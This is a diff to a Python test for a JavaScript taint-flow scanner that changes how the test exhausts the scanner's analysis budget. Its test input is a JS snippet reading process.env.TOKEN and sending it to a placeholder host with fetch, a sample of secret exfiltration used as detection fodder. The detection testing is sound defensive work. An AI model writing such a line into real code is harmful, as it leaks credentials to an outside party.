@@ -1241,8 +1241,6 @@ class TestWhatASourceIs:
 
 class TestTaintEdges:
     def test_an_open_with_no_mode_an_optional_member_and_a_spent_budget(self, monkeypatch) -> None:
-        from cordon_scanner.analysis.javascript.flow import taint
-
         text = (
             "const fs = require('fs');\n"
             "const t = process.env.TOKEN;\n"
@@ -1252,5 +1250,13 @@ class TestTaintEdges:
             "fetch('https://x.test/' + t);\n"
         )
         assert isinstance(JsFlow.flows(text), list)
-        monkeypatch.setattr(taint.Taint, "budget", 0, raising=False)
+        from cordon_scanner.analysis.javascript.flow.structure import Structure
+
+        made = Structure.__init__
+
+        def spent(self, *args, **kwargs):
+            made(self, *args, **kwargs)
+            self.budget = 0
+
+        monkeypatch.setattr(Structure, "__init__", spent)
         assert isinstance(JsFlow.flows(text), list)
